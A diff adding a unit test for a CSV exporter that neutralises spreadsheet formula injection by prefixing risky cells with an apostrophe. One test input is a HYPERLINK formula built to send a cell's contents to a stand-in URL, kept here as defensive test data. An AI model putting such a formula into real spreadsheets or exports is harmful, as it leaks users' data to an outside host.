@@ -87,4 +87,22 @@ describe('CSV', () => {
   it('negative amounts keep their sign', () => {
     expect(csvAmount('-20')).toBe('-20,000');
   });
+
+  it('review fix: a label a spreadsheet would run as a formula is made plain text', () => {
+    const csv = toCsv(
+      ['Libellé', 'Montant'],
+      [
+        ['=HYPERLINK("https://x/?"&A1;"clic")', csvAmount('-20')],
+        ['+33 6 00', '-12,5'],
+        ['@SUM(A1)', '-'],
+        ['-FRAIS', csvAmount('5')],
+      ],
+    );
+    expect(csv.slice(1).split('\r\n').slice(1, 5)).toEqual([
+      `"'=HYPERLINK(""https://x/?""&A1;""clic"")";-20,000`,
+      `'+33 6 00;-12,5`,
+      `'@SUM(A1);'-`,
+      `'-FRAIS;5,000`,
+    ]);
+  });
 });
